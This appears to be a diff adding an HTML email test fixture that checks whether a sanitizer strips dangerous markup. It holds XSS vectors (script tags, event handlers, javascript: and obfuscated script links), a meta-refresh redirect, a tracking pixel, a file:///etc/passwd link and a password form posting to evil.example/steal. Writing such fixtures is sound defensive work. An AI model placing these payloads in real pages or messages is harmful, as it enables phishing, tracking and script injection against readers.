@@ -1,0 +1,11 @@
+<html><head><base href="https://evil.example/"><meta http-equiv="refresh" content="0;url=https://evil.example/go"><link rel="stylesheet" href="https://evil.example/x.css"><script>document.title='x'</script><style>@import url(https://evil.example/y.css);body{background:url(https://evil.example/bg.png)}p.warn{behavior:url(x.htc);-moz-binding:url(x.xml#y)}</style></head>
+<body onload="alert(1)"><p class="warn" onclick="alert(2)">This mail tries a few tricks. You should see only words.</p>
+<a href="javascript:alert(3)">script link</a> | <a href=" java&#10;script:alert(4)">hidden script link</a> | <a href="data:text/html,<script>alert(5)</script>">data link</a> | <a href="file:///etc/passwd">file link</a> | <a href="vbscript:x">vb link</a> | <a href="//evil.example/y">no scheme</a> | <a href="/relative">relative link</a> | <a href="HTTPS://example.com/fine">good link</a>
+<iframe src="https://evil.example/frame"></iframe><object data="https://evil.example/o.swf"><embed src="https://evil.example/e.swf">Object text</object>
+<svg width="200" height="60"><script>alert(6)</script><a xlink:href="javascript:alert(7)"><text x="10" y="20">svg text</text></a><foreignObject><body onload="alert(8)"></body></foreignObject></svg>
+<form action="https://evil.example/steal" method="post"><label>Password <input type="password" name="p" value="" placeholder="Your password"></label> <select><option>One<option selected>Two</select> <textarea rows="2">Some text</textarea> <button type="submit">Send it</button> <input type="submit" value="Log in"><input type="hidden" name="x" value="hidden value"><input type="image" src="https://evil.example/i.png" alt="picture button"></form>
+<img src="https://evil.example/track.gif?id=77" width="1" height="1"><img src="x" onerror="alert(9)" alt="broken picture"><img src="https://evil.example/big.png" width="99999999" height="99999999" alt="huge">
+<video autoplay src="https://evil.example/v.mp4">Video fallback</video><audio src="https://evil.example/a.mp3" autoplay></audio>
+<noscript><p>Text for readers without scripts</p></noscript><template><p>template text</p></template>
+<table><tr><td><table><tr><td><a href="https://example.com/in">nested link</a></td></tr></table></td></tr></table>
+<math><mi>x</mi></math><marquee>moving text</marquee><blink>blinking text</blink><plaintext><b>the end</b>
